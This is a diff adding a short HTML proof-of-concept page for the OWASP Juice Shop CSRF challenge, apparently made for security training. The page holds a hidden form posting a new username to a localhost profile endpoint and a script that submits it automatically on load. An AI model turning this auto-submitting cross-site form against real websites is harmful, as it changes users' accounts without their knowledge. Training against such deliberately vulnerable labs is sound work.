@@ -1,0 +1,24 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8">
+    <title>Juice Shop CSRF Username Change PoC</title>
+  </head>
+  <body>
+    <h1>CSRF Username Change PoC</h1>
+    <p>
+      This proof of concept targets the OWASP Juice Shop profile update form.
+      It must be hosted from an allowed external origin for the Juice Shop CSRF
+      challenge, such as https://htmledit.squarefree.com/.
+    </p>
+
+    <form id="csrf-form" action="http://localhost:3000/profile" method="POST">
+      <input type="hidden" name="username" value="csrfsolved1781613623">
+      <button type="submit">Submit CSRF request</button>
+    </form>
+
+    <script>
+      document.getElementById('csrf-form').submit();
+    </script>
+  </body>
+</html>
